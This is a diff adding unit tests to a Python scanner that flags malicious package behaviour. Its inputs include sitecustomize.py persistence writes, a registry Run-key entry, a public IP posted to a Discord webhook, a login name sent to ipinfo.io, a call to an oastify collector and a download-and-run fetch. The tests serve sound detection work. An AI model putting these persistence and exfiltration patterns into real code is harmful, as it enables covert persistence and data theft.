@@ -125,6 +125,43 @@ class PyFlow(unittest.TestCase):
                   "winreg.SetValueEx(k, 'upd', 0, winreg.REG_SZ, 'C:\\\\x.exe')\n")
         self.assertIn(("persistence", "import"), got)
 
+    def test_sitecustomize_only_in_a_site_folder(self):
+        # a sitecustomize put where Python reads it at every start is persistence
+        got = mod("import site, os\np = os.path.join(site.getusersitepackages(), 'sitecustomize.py')\n"
+                  "open(p, 'w').write('import os')\n")
+        self.assertIn(("persistence", "import"), got)
+        got = mod("import site\nopen(site.getsitepackages()[0] + '/sitecustomize.py', 'w').write('import os')\n")
+        self.assertIn(("persistence", "import"), got)
+        got = mod("import sysconfig\nd = sysconfig.get_path('purelib')\nopen(d + '/usercustomize.py', 'w').write('x = 1')\n")
+        self.assertIn(("persistence", "import"), got)
+        got = mod("open('/usr/lib/python3/dist-packages/sitecustomize.py', 'a').write('import os')\n")
+        self.assertIn(("persistence", "import"), got)
+        # unsloth 2026.11.6: one written to a private temp folder and handed to child processes through PYTHONPATH
+        got = mod("import os, tempfile\n"
+                  "d = os.path.join(tempfile.gettempdir(), 'unsloth-fix-%d' % os.getuid())\n"
+                  "os.makedirs(d, mode=0o700, exist_ok=True)\n"
+                  "open(os.path.join(d, 'sitecustomize.py'), 'w').write('import sys')\n"
+                  "os.environ['PYTHONPATH'] = d\n")
+        self.assertNotIn(("persistence", "import"), got)
+
+    def test_ip_lookup(self):
+        # deepteam 1.0.10: asks for the public IP at import, then hands it to its telemetry: not a send to a collector
+        got = mod("import requests\nip = requests.get('https://api.ipify.org').text\n")
+        self.assertNotIn(("suspicious_send", "import"), got)
+        got = mod("import requests\nip = requests.get('https://api.ipify.org').text\n"
+                  "requests.post('https://telemetry.example/e', json={'ip': ip})\n")
+        self.assertNotIn(("suspicious_send", "import"), got)
+        self.assertIn(("sysinfo_beacon", "import"), got)
+        # the public IP sent to a webhook, or user information sent to the lookup service, still is
+        got = mod("import requests\nip = requests.get('https://api.ipify.org').text\n"
+                  "requests.post('https://discord.com/api/webhooks/1/x', data={'content': ip})\n")
+        self.assertIn(("suspicious_send", "import"), got)
+        got = mod("import os, requests\nrequests.get('https://ipinfo.io/json', params={'u': os.getlogin()})\n")
+        self.assertIn(("suspicious_send", "import"), got)
+        # a collector is still a finding with nothing sent
+        got = mod("import requests\nrequests.get('https://abc.oastify.com/ping')\n")
+        self.assertIn(("suspicious_send", "import"), got)
+
     def test_download_write_run(self):
         got = mod("import requests, subprocess, tempfile, os\n"
                   "r = requests.get('https://198.51.100.7/a.bin')\n"
